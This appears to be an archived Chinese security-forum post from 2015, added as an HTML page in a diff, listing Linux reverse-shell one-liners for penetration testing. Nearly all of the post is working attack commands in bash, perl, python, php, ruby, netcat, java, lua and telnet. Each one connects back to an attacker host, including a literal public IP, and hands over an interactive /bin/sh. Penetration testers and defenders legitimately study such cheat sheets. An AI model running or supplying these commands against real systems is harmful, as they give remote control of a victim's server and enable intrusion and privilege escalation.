@@ -1,0 +1,157 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>linux下各种反弹shell脚本</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>linux下各种反弹shell脚本</h1>
+
+<div class="meta">
+
+作者：ptpy007
+
+<br>
+
+发布时间：2015-01-23 16:42:05
+
+<br>
+
+浏览：6325
+
+&nbsp;&nbsp;
+
+评论：8
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">linux下各种反弹shell脚本</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2015-01-23 16:42:05</span>
+<span class="meta_comments"><a href="articles-29144.html#comments">8</a></span>
+                        <span class="meta_author"><a href="members-profile-6790.html" title="ptpy007" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ptpy007</a></span>
+                        <span class="meta_eyes">6325</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">大家在做渗透测试的时候，遇到linux的服务器，想反弹shell回来本地溢出提权，怎么办？上传反弹脚本？当然可以，今天再告诉大家几种方法，国外大牛和国内大牛整理的，希望大家喜欢。 <br>
+<br>
+bash版本：<div id="code4"><pre><code>/bin/bash -i &gt;&amp; /dev/tcp/10.0.0.1/8080 0&gt;&amp;1&nbsp;&nbsp;</code></pre></div>注意这个是由解析shell的bash完成，所以某些情况下不支持 <br>
+<br>
+perl版本:<div id="code0"><pre><code class="perl">perl -e 'use Socket;$i="10.0.0.1";$p=1234;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");};'&nbsp;&nbsp;</code></pre></div>python版本：<div id="code1"><pre><code class="python">python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'&nbsp;&nbsp;</code></pre></div>php版本：<div id="code2"><pre><code class="php">php -r '$sock=fsockopen("10.0.0.1",1234);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'&nbsp;&nbsp;</code></pre></div>ruby版本：<div id="code5"><pre><code>ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i &lt;&amp;%d &gt;&amp;%d 2&gt;&amp;%d",f,f,f)'&nbsp;&nbsp;</code></pre></div>nc版本：<div id="code6"><pre><code>1&nbsp;&nbsp;nc -e /bin/sh 10.0.0.1 1234&nbsp;&nbsp;<br>
+2&nbsp;&nbsp;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc 10.0.0.1 1234 &gt;/tmp/f&nbsp;&nbsp;<br>
+3&nbsp;&nbsp;nc x.x.x.x 8888|/bin/sh|nc x.x.x.x 9999&nbsp;&nbsp;</code></pre></div>java版本<div id="code3"><pre><code class="java">r = Runtime.getRuntime()&nbsp;&nbsp;<br>
+p = r.exec(["/bin/bash","-c","exec 5&lt;&gt;/dev/tcp/10.0.0.1/2002;cat &lt;&amp;5 | while read line; do \$line 2&gt;&amp;5 &gt;&amp;5; done"] as String[])&nbsp;&nbsp;<br>
+p.waitFor()&nbsp;&nbsp;</code></pre></div>lua版本：<div id="code7"><pre><code>lua -e "require('socket');require('os');t=socket.tcp();t:connect('10.0.0.1','1234');os.execute('/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3');"&nbsp;&nbsp;</code></pre></div>nc不使用-e：<div id="code8"><pre><code>Hacker:nc -lvnp listenport<br>
+Victim:mknod /tmp/backpipe p<br>
+Victim:/bin/sh 0&lt;/tmp/backpipe | nc attackerip listenport 1&gt;/tmp/backpipe</code></pre></div>不使用nc<div id="code9"><pre><code>Method 1:<br>
+Hacker: nc -nvlpp 8080<br>
+Victim: /bin/bash -i &gt; /dev/tcp/173.214.173.151/8080 0&lt;&amp;1 2&gt;&amp;1<br>
+Method 2:<br>
+Hacker: nc -nvlpp8080<br>
+Victim: mknod backpipe p &amp;&amp; telnet 173.214.173.151 8080 0backpipe<br>
+Method 3:<br>
+Hacker: nc -nvlpp8080<br>
+Hacker: nc -nvlpp8888<br>
+Victim: telnet 173.214.173.151 8080 | /bin/bash | telnet 173.214.173.151 8888</code></pre></div>【参考文献】: <br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.waitalone.cn%2Flinux-shell-rebound-under-way.html" target="_blank">http://www.waitalone.cn/linux-shell-rebound-under-way.html</a> <br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fzone.wooyun.org%2Fcontent%2F5064" target="_blank">http://zone.wooyun.org/content/5064</a> <br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fpentestmonkey.net%2Fcheat-sheet%2Fshells%2Freverse-shell-cheat-sheet" target="_blank">http://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet</a></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6790.html"><span>ptpy007</span></a><span class="posts">50篇文章</span><span class="posts">198篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
